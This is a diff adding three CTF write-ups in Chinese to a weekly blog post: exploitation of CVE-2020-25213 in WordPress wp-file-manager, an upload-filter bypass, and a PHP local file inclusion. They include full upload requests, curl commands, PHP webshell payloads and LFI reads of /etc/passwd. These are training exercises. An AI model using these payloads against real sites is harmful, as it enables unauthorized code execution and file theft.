@@ -1,4 +1,4 @@
-﻿---
+---
 title: "2026年11月第1周周报"
 date: 2026-11-07
 published: 2026-11-07
@@ -21,6 +21,7 @@ image: ./images/cover3.jpg
 <a href="#四ctfshow" style="flex:none;padding:0.35rem 0.6rem;border-radius:0.5rem;background:rgba(128,128,128,0.14);font-weight:600;text-decoration:none;white-space:nowrap;">四.CTFshow</a>
 <a href="#week4" style="flex:none;padding:0.35rem 0.6rem;border-radius:0.5rem;background:rgba(128,128,128,0.14);font-weight:600;text-decoration:none;white-space:nowrap;">WEEK4</a>
 <a href="#week5" style="flex:none;padding:0.35rem 0.6rem;border-radius:0.5rem;background:rgba(128,128,128,0.14);font-weight:600;text-decoration:none;white-space:nowrap;">WEEK5</a>
+<a href="#week6" style="flex:none;padding:0.35rem 0.6rem;border-radius:0.5rem;background:rgba(128,128,128,0.14);font-weight:600;text-decoration:none;white-space:nowrap;">WEEK6</a>
 </div>
 
 
@@ -83,6 +84,10 @@ image: ./images/cover3.jpg
   - [五.邻里交换所 php2shell](#五邻里交换所-php2shell)
   - [六.hyw工业 DOCX 元数据 XXE](#六hyw工业-docx-元数据-xxe)
   - [agent搭建训练本地与线上](#agent搭建训练本地与线上)
+- [WEEK6](#week6)
+  - [七.2025新春挑战赛-入侵分析（Web-插件漏洞 CVE-2020-25213）](#七2025新春挑战赛-入侵分析web-插件漏洞-cve-2020-25213)
+  - [八.极客大挑战 2023 web-n00b_Upload（Web-文件上传 RCE）](#八极客大挑战-2023-web-n00b_uploadweb-文件上传-rce)
+  - [九.ctfshow web4（Web-文件包含 LFI）](#九ctfshow-web4web-文件包含-lfi)
 
 ---
 #  一.CTFshow SQL 
@@ -4425,9 +4430,512 @@ docx (ZIP)
 ```text
 SYC{f08e4d41-2fb5-4f8f-bd86-fb27936d4db3}
 ```
+
 ## agent搭建训练本地与线上
 ![alt text](image-100.png)
 #### 1.本次续加训练不仅加了图形化，还加了本地模型的自我学习提升能力，让qwen3+coder能够在他自己或我解新题成功时能够保存其解题思路，而且还补充了30几种题型tools调用链路，还加了100多道高质量训练具有唯一真实轨迹题
 #### 2.deepseek chat也能熟练调用本机工具，不过因为我现在的本机agent的思维方式不够我还没将其接上，现在是chat执行+resoner规划
 #### 3.后面几天将高质量题补充到486{也就是8g显卡目前的理论极限}
 #### 4.加题的过程本质就是在训练ai调用工具的能力和独立完成长链条新题的能力
+
+
+---
+# WEEK6
+
+## 七.2025新春挑战赛-入侵分析（Web-插件漏洞 CVE-2020-25213）
+
+> 题目类型：**Web - WordPress 插件漏洞（CVE 复现）＋ 目录扫描 / OSINT**
+> 平台：CTF+（2025新春挑战赛）
+> 容器：`http://80-a98c8417-2ebb-4b7f-a62f-afcdfdb753e9.challenge.ctfplus.cn`
+> Flag 格式：`flag{CVE编号_插件名}`（hint1：插件名全小写；hint2：去掉版本号）
+
+### 1.这题的 flag 不是"读"出来的
+
+题面给的是场景：一位科幻作者的 WordPress 博客被植入 webshell、后台登不上，凶手用的是**某个 WordPress 插件漏洞**，要求你复现攻击过程与入侵路径。
+
+注意 flag 格式 `flag{CVE编号_插件名}` —— <font color="red">答案不是容器里的某个文件，而是"攻击者用的是哪个 CVE、打的哪个插件"</font>。所以这题本质是**指纹识别 + 漏洞归因**，先认站点、再认插件、最后把版本对到 CVE 编号上。
+
+### 2.信息收集：先认出这是 WordPress
+
+访问首页，页面标题是「喵喵的小窝」，HTML 里出现三处特征：
+
+```text
+/wp-content/themes/twentytwentyfive/style.css?ver=1.0
+/xmlrpc.php?rsd
+/index.php?rest_route=/
+```
+
+`wp-content`、`xmlrpc.php`、`rest_route` 这三个词只要出现一个就基本能定性 WordPress，这里是三个全中。顺手看 `/?rest_route=/`，返回：
+
+```json
+{"name":"喵喵的小窝","namespaces":["oembed/1.0","wp/v2","wp-site-health/v1","wp-block-editor/v1"],...}
+```
+
+只有核心命名空间、没有任何插件注册的 REST 路由 —— 说明插件没在这个接口上暴露自己，得换别的路子找插件。
+
+### 3.目录扫描：把插件目录和 readme 翻出来
+
+WordPress 的插件固定放在 `/wp-content/plugins/<插件名>/`，而 WordPress.org 分发的插件一定带一个 `readme.txt`，里面写着 `Stable tag`（当前版本号）。<font color="red">这就等于"不用登录也能读到插件版本"的标准入口</font>。
+
+直接打：
+
+```http
+GET /wp-content/plugins/wp-file-manager/readme.txt HTTP/1.1
+Host: 80-a98c8417-2ebb-4b7f-a62f-afcdfdb753e9.challenge.ctfplus.cn
+```
+
+响应开头就是版本信息：
+
+```text
+=== File Manager ===
+Contributors: mndpsingh287
+Tags: wp-file-manager, elfinder, file manager, ...
+Requires at least: 4.0
+Tested up to: 5.4.1
+Requires PHP: 5.2.4
+Stable tag: 6.0
+License: GPLv2 or later
+```
+
+![alt text](./images/weekly/image-102.png)
+
+`Stable tag: 6.0` —— 装的是 **File Manager 6.0**，插件目录名 `wp-file-manager`，也就是大家常说的 WP File Manager。
+
+### 4.版本对上 CVE
+
+wp-file-manager 的任意文件上传漏洞是 **CVE-2020-25213**，影响 **< 6.9**（6.9 版本才修）。这里 6.0 明显在受影响区间里。
+
+漏洞成因说白了就一句：<font color="red">插件把 elFinder 的 PHP 连接器 `lib/php/connector.minimal.php` 直接丢在 web 目录里，既没做登录校验、也没做 nonce 校验，而 elFinder 的 `upload` 命令又允许上传任意后缀（包括 `.php`）</font>。于是任何人往这个 connector POST 一个文件，文件就落在 `lib/files/` 下，并且被 PHP 正常解析。
+
+### 5.确认入口真的没设防
+
+```http
+GET /wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php HTTP/1.1
+```
+
+响应正文只有 27 字节：
+
+```json
+{"error":["errUnknownCmd"]}
+```
+
+![alt text](./images/weekly/image-103.png)
+
+这是 elFinder 的标准应答格式 —— 它连"你没给 cmd 参数"这种话都愿意回，说明**请求已经进到 elFinder 的处理逻辑里了**，没有 403、没有跳登录。正常做过鉴权的站点，这里应该是 403 或直接跳 `wp-login.php`。
+
+### 6.手动构造上传（Burp 或 curl，不写脚本）
+
+elFinder 的 `upload` 命令要这几个 multipart 字段：
+
+| 字段 | 值 | 含义 |
+|---|---|---|
+| `reqid` | `17457a1fe6959` | 请求编号，随便给一个即可 |
+| `cmd` | `upload` | 要执行的命令：上传 |
+| `target` | `l1_Lw` | 目标目录的 hash。`l1_` 是卷 id，`Lw` 是 base64 的 `/`，合起来就是"根目录" |
+| `mtime[]` | `1576045135` | 文件时间戳，给个数字就行 |
+| `upload[]` | 文件本体 | 真正上传的内容 |
+
+先准备一个只回显的测试马（不要放真后门，验证通了就够）：
+
+```php
+<?php echo "wpfm-poc-ok-".(7*7); ?>
+```
+
+Burp Repeater 里发原始报文（boundary 随便定，前后要一致）：
+
+```http
+POST /wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php HTTP/1.1
+Host: 80-a98c8417-2ebb-4b7f-a62f-afcdfdb753e9.challenge.ctfplus.cn
+Content-Type: multipart/form-data; boundary=----wpfm
+Content-Length: <自动>
+
+------wpfm
+Content-Disposition: form-data; name="reqid"
+
+17457a1fe6959
+------wpfm
+Content-Disposition: form-data; name="cmd"
+
+upload
+------wpfm
+Content-Disposition: form-data; name="target"
+
+l1_Lw
+------wpfm
+Content-Disposition: form-data; name="mtime[]"
+
+1576045135
+------wpfm
+Content-Disposition: form-data; name="upload[]"; filename="poc.php"
+Content-Type: image/png
+
+<?php echo "wpfm-poc-ok-".(7*7); ?>
+------wpfm--
+```
+
+命令行等价的写法（字段一一对应，`filename` 故意带 `.php`，`type` 假装成图片）：
+
+```bash
+curl -s -X POST "$BASE/wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php" \
+  -F "reqid=17457a1fe6959" -F "cmd=upload" -F "target=l1_Lw" \
+  -F "mtime[]=1576045135" -F "upload[]=@poc.php;type=image/png"
+```
+
+返回的 JSON 直接告诉你文件落在哪：
+
+```json
+{"added":[{"mime":"text/x-php","size":"35","name":"poc.php",
+"url":"\/wp-content\/plugins\/wp-file-manager\/lib\/php\/..\/files\/poc.php"}],...}
+```
+
+<font color="red">这里有个坑：`url` 里写的是 `lib/php/../files/`，浏览器不会帮你解 `..`，要自己算成 `lib/files/`</font>：
+
+```text
+/wp-content/plugins/wp-file-manager/lib/php/   ← connector 所在目录
+/wp-content/plugins/wp-file-manager/lib/files/ ← upload 的落地目录（php 的上一级/../files）
+```
+
+访问落地文件：
+
+```text
+http://80-a98c8417-2ebb-4b7f-a62f-afcdfdb753e9.challenge.ctfplus.cn/wp-content/plugins/wp-file-manager/lib/files/poc.php
+```
+
+页面回显 `wpfm-poc-ok-49` —— 上传的 PHP 被服务器执行了，RCE 成立。
+
+![alt text](./images/weekly/image-104.png)
+
+（官方讨论区的做法是把这个马换成一句话 `<?php eval($_POST['cmd']); ?>`，再用蚁剑连上去看目录、找 webshell 痕迹；那是"复现入侵路径"的后渗透部分，对拿 flag 不是必需的。）
+
+### 7.入侵路径还原：容器里留下的痕迹
+
+题面还要求"复现入侵路径"。这个容器的 Apache 开着目录索引（autoindex），所以攻击者留下的东西基本是摊在明面上的，直接翻目录就能看到：
+
+```text
+/wp-content/uploads/2025/01/                     wp-file-manager.6.0.zip      ← 6.0 版插件的安装包
+/wp-content/plugins/wp-file-manager/lib/files/   config.php   phpinfo.php      ← phpinfo 探针，落在 connector 的上传目录里
+/wp-content/uploads/wp-file-manager-pro/fm_backup/            (空目录)        ← 插件自带的备份目录
+```
+
+把它们串起来，就是一条完整的入侵链：
+
+1. **装插件**：`uploads/2025/01/wp-file-manager.6.0.zip` 说明这台博客装的是 6.0 版安装包 —— 版本就此定死。
+2. **探活**：攻击者先用 `connector.minimal.php` 的 upload 命令传了一个 `phpinfo.php` 到 `lib/files/`，确认"能写 php、能被解析"。（这个文件现在还躺在目录里，就是你复现时最好的物证。）
+3. **落马**：确认可解析后，把探针换成一个能执行命令的马，用蚁剑连上去改后台密码、往主题/文章里插内容 —— 对应题面"被植入 webshell、后台登不上"。
+4. **归因**：入口只有一个，`wp-file-manager 6.0` 的未授权上传，即 **CVE-2020-25213**。
+
+先看安装包留下的版本证据：
+
+![alt text](./images/weekly/image-106.png)
+
+`uploads/2025/01/wp-file-manager.6.0.zip`，3.5M —— 站点装的就是这个 6.0 版。
+
+再看 connector 的上传目录：
+
+![alt text](./images/weekly/image-105.png)
+
+`lib/files` 里只有两个文件：`config.php` 是插件自带的配置，`phpinfo.php` 只有 **22 字节**（内容就一句 phpinfo），却能被正常执行、吐出 88KB 的 PHP 信息页 —— 这就是攻击者落地 webshell 前先用的探针。
+
+<font color="red">所以这题的"入侵路径"不是猜的：`uploads` 里的 zip 定版本，`lib/files` 里的 phpinfo 定入口，两者指向同一个插件。</font>
+
+### 8.把 flag 拼出来
+
+- hint1 插件名全小写 → `wp-file-manager`
+- hint2 去掉版本号 → 只留 `CVE-2020-25213`
+- 格式 `flag{CVE编号_插件名}` → 中间用下划线连接
+
+<font color="red">**提交值：flag{CVE-2020-25213_wp-file-manager}**</font>
+
+### 9.知识点小结
+
+| 考点 | 要点 |
+|---|---|
+| 站点指纹 | `wp-content` / `xmlrpc.php` / `rest_route` 三选一即可定性 WordPress |
+| 插件枚举 | 插件必在 `/wp-content/plugins/<名>/`，`readme.txt` 的 `Stable tag` 就是版本 |
+| 版本→CVE | wp-file-manager < 6.9 = CVE-2020-25213（未授权上传） |
+| 未授权判定 | connector 回 `{"error":["errUnknownCmd"]}` 而不是 403 = 裸奔 |
+| 关键参数 | `cmd=upload`+`target=l1_Lw`（`Lw`=base64("/")）+`upload[]` |
+| 路径陷阱 | 返回的 `url` 带 `../`，真实落地目录是 `lib/files/` |
+| 题型本质 | flag 是"CVE 编号 + 插件名"，考的是归因不是提权 |
+
+### 10.名词解释
+
+- **elFinder**：一个开源的 web 文件管理器（类似网页版资源管理器），本身不带鉴权，靠调用方自己做权限。
+- **connector**：elFinder 的服务端入口文件，前端所有文件操作都 POST 到它这里。
+- **CVE**：公共漏洞编号（Common Vulnerabilities and Exposures），一个编号对应一个已公开的漏洞。
+- **multipart/form-data**：带文件上传的表单编码，用 boundary 分隔每个字段。
+- **指纹识别**：根据页面特征（路径、header、报错）判断对方用了什么框架/插件。
+
+**一句话总结**：<font color="red">这题根本没让你打进去，是让你"认出来"——首页三个 WordPress 特征认出框架，`readme.txt` 的 `Stable tag: 6.0` 认出插件版本，再把 6.0 对到 CVE-2020-25213，flag 就是 `flag{CVE-2020-25213_wp-file-manager}`；顺手 POST 一次 connector 只是为了证明这个 CVE 在这个容器上确实成立。</font>
+
+## 八.极客大挑战 2023 web-n00b_Upload（Web-文件上传 RCE）
+
+### 1.题目与思路
+
+| 项 | 内容 |
+|---|---|
+| 题目 | 极客大挑战 2023 · web-n00b_Upload |
+| 类型 | Web / 文件上传（后缀 + 文件头 + 内容三重校验） |
+| 入口 | `POST /upload_file.php`，文件字段名 `file` |
+| 结果 | 传上 PHP 短标签马，`www-data` 权限执行命令 |
+| Flag | `GEEK{a86803cb-bd59-4da3-9545-9aa3b6ccb8bb}` |
+
+**一句话思路**：这题摆了三道关（后缀、文件头、内容），但每一关都只做了"表面功夫"，三个洞拼起来就是一个 `GIF89a` 开头的短标签马。
+
+---
+
+### 2.先摸接口
+
+首页就一个上传表单：
+
+```html
+<form action="upload_file.php" method="post" enctype="multipart/form-data">
+  <input type="file" name="file" id="file">
+  <input type="submit" name="submit" value="提交">
+</form>
+<!-- Apache/2.4.10 (Debian) -->
+```
+
+`enctype="multipart/form-data"` 说明文件是走 multipart 分段传的，文件名、类型、内容各自是独立字段 —— <font color="red">后面能"骗过校验"，靠的就是这几个字段可以被分别伪造。</font>
+
+---
+
+### 3.把报错当"说明书"，逐关试探
+
+#### 1.先直传 `shell.php`
+
+```text
+你传的什么文件？
+```
+
+#### 2.换后缀：`.php5` / `.phtml` / `.pht`
+
+```text
+你传的什么文件？
+```
+
+说明第一关是**后缀白名单**，`.php` 系全部拒。
+
+#### 3.传一张正经 jpg（文件名 `shell.jpg`）
+
+```text
+后缀过了
+头部过了
+你上传的内容一看就是木马
+```
+
+<font color="red">三句回显正好对应三关：后缀过了（第 1 关）、头部过了（第 2 关）、内容被拦（第 3 关）。题目把检测顺序都告诉你了，等于给了施工图。</font>
+
+---
+
+### 4.第一关 + 第三关：GIF89a 文件头 + `<?=` 短标签
+
+#### 1.文件头
+
+第二关查的是文件头（magic bytes），GIF 的文件头是 ASCII 的 `GIF89a`，直接写在文件最前面就行：
+
+```php
+GIF89a<?=system($_GET["c"]);?>
+```
+
+#### 2.内容检测为什么拦不住 `<?=`
+
+服务端的内容检测只匹配 `<?php` 这个字面串，而 `<?=` 是 **echo 短标签**：自 PHP 5.4 起恒可用，不依赖 `short_open_tag` 配置，等价于 `<?php echo ...; ?>`。
+
+<font color="red">检测规则写的是"关键词黑名单"，而 PHP 的"开标签"有好几种写法（`<?php`、`<?=`、`<%` 历史遗留），黑名单只堵了一种，剩下的一种照样能执行。</font>
+
+---
+
+### 5.第二关：`filename` 参数偷换后缀
+
+光有内容还不够，落盘必须是 `.php` 才会被解析。这里靠一个**同名不同源的参数**：
+
+```text
+multipart 里 file 段自己的 filename：shell.php
+POST 里另带一个普通字段：filename=shell.jpg
+```
+
+服务端拿 `$_POST['filename']` 去做后缀白名单校验（看到 `.jpg` 放行），但真正落盘时用的是上传文件自己的名字（`$_FILES['file']['name']`，`.php`）。
+
+<font color="red">校验用的值和最终使用的值来自两个不同来源，这就是"参数混淆"：你校验的是 A，我保存的是 B。上传题里这类洞比"后缀黑名单"还常见。</font>
+
+---
+
+### 6.完整请求（Burp Repeater 或 curl）
+
+```bash
+curl -s -i \
+  -F "file=@shell.php;filename=shell.php;type=image/gif" \
+  -F "filename=shell.jpg" \
+  -F "submit=提交" \
+  "http://<target>/upload_file.php"
+```
+
+响应关键三行 + 落地路径：
+
+```text
+后缀过了
+头部过了
+文件内容好像没问题
+文件存储在: uploadtest/728511_6b0bba8693458.php
+```
+
+注意落盘名是 `728511_` 前缀 + 原文件名，<font color="red">前缀是服务端加的随机数，说明它做了"文件名随机化"，但没做"后缀白名单"，随机化挡不住解析。</font>
+
+---
+
+### 7.连马执行命令
+
+```http
+GET /uploadtest/728511_6b0bba8693458.php?c=id
+```
+
+```text
+GIF89auid=82(www-data) gid=82(www-data)
+```
+
+`GIF89a` 被原样输出，是因为它在 `<?=` 之前、属于 HTML 文本，浏览器/终端都会照显。
+
+接着找 flag：
+
+```http
+GET /uploadtest/728511_6b0bba8693458.php?c=ls -la /;cat /flag*
+```
+
+```text
+-rw-r--r-- 1 root root 43 /flag
+GEEK{a86803cb-bd59-4da3-9545-9aa3b6ccb8bb}
+```
+
+---
+
+### 8.复盘要点
+
+| 关卡 | 检测手段 | 绕过点 |
+|---|---|---|
+| 后缀 | 白名单 | `POST filename` 与 `$_FILES['name']` 不同源 |
+| 文件头 | magic bytes | 前置 `GIF89a` |
+| 内容 | `<?php` 关键词 | 换 `<?=` 短标签 |
+| 落盘 | 随机前缀 | 只防重名，不防解析 |
+| 解析 | Apache 按后缀交给 PHP | 后缀仍是 `.php` |
+
+---
+
+### 9.名词解释
+
+- **multipart/form-data**：带文件上传的表单编码，`filename`、`Content-Type`、正文各自独立，都能被单独改写。
+- **magic bytes（文件头）**：文件开头几个字节，用来判断真实类型，GIF 是 `GIF89a`。
+- **短标签 `<?=`**：等价于 `<?php echo`，PHP 5.4 起始终可用。
+- **参数混淆**：校验用的参数名和实际取值用的参数名不一致，攻击者分别喂不同值。
+
+**一句话总结**：<font color="red">三关都是"看得见但没看仔细"：文件头加个 `GIF89a`、内容换成 `<?=`、后缀用 `filename` 参数偷换，最后落盘仍是 `.php`，一句话木马就活了。</font>
+
+---
+
+## 九.ctfshow web4（Web-文件包含 LFI）
+
+### 1.题目与思路
+
+| 项 | 内容 |
+|---|---|
+| 题目 | ctf.show · web4 |
+| 类型 | Web / 文件包含（LFI，任意文件读取） |
+| 入口 | `GET /?url=` |
+| 结果 | 读系统文件定位 webroot，读 webroot 上一级拿 flag |
+| Flag | `ctfshow{b8811611-4249-46d0-b7c0-d1c5fe49b36b}` |
+
+**一句话思路**：源码就一行 `include($_GET['url'])`，没有任何过滤。那就把 `include` 当成"文件读取器"用：先读 `/etc/passwd` 证明能读，再读 nginx 配置找到网站根目录，最后去根目录的**上一级**拿 flag。
+
+---
+
+### 2.源码
+
+```php
+<?php include($_GET['url']); ?>
+```
+
+`include` 的两个特点决定了这题怎么打：
+
+```text
+1. 被包含的文件如果存在，就"读进来执行"
+2. 文件不存在时只给 warning，页面继续往下走
+```
+
+所以 `.php` 文件会被当代码跑，`.txt`、`passwd` 这种非 PHP 文件会被**原样输出** —— 后者正是"任意文件读取"的来源。
+
+---
+
+### 3.确认 LFI
+
+```http
+GET /?url=/etc/passwd HTTP/1.1
+```
+
+```text
+root:x:0:0:root:/root:/bin/ash
+```
+
+`/bin/ash` 说明容器是 Alpine。<font color="red">能读到 `/etc/passwd` 就等于拿到了"任意文件读取"的通行证，剩下的只是找文件。</font>
+
+---
+
+### 4.找 flag：先把常见路径过一遍
+
+```text
+/flag
+/flag.txt
+/tmp/flag.txt
+/var/www/html/flag.php
+```
+
+`/tmp/flag.txt` 回了一个 `flag_here` —— 假的，干扰项。
+
+---
+
+### 5.读 nginx 配置定位 webroot
+
+```http
+GET /?url=/etc/nginx/nginx.conf
+```
+
+```text
+root /var/www/html;
+```
+
+<font color="red">这一步是整题的关键：`include` 的视角是**整个文件系统**，而 nginx 只把 `/var/www/html` 暴露给浏览器。既然能读系统文件，就没必要被 webroot 框住。</font>
+
+---
+
+### 6.flag 在 webroot 上一级
+
+```http
+GET /?url=/var/www/flag.txt
+```
+
+```text
+ctfshow{b8811611-4249-46d0-b7c0-d1c5fe49b36b}
+```
+
+为什么是上一级？出题人的习惯：webroot 里放业务代码，flag 放在 webroot **旁边**（`/var/www/` 而不是 `/var/www/html/`），这样浏览器直接访问不到，但 `include` 能读到。
+
+---
+
+### 7.复盘要点
+
+| 步骤 | 目的 | 命令 |
+|---|---|---|
+| 1 | 证明能读文件 | `?url=/etc/passwd` |
+| 2 | 排掉假 flag | `?url=/tmp/flag.txt` |
+| 3 | 找真实 webroot | `?url=/etc/nginx/nginx.conf` |
+| 4 | 读上一级 | `?url=/var/www/flag.txt` |
+
+---
+
+### 8.名词解释
+
+- **LFI（Local File Inclusion）**：本地文件包含，用户能控制被包含的文件路径。
+- **include vs readfile**：`include` 会执行 PHP 代码，`readfile` 只输出内容；本题用 `include` 读非 PHP 文件，等价于读取。
+- **webroot**：Web 服务器对外暴露的目录（这里是 `/var/www/html`）。
+- **干扰项**：出题人故意放的假 flag，用来消耗你的时间。
+
+**一句话总结**：<font color="red">`include` 没有过滤，就先当读取器用；读 `/etc/passwd` 证明能读，读 `nginx.conf` 找到 webroot，再去 webroot 上一级的 `/var/www/flag.txt` 拿真 flag —— 别在 `/flag` 和 `/tmp/flag.txt` 上耗时间。</font>
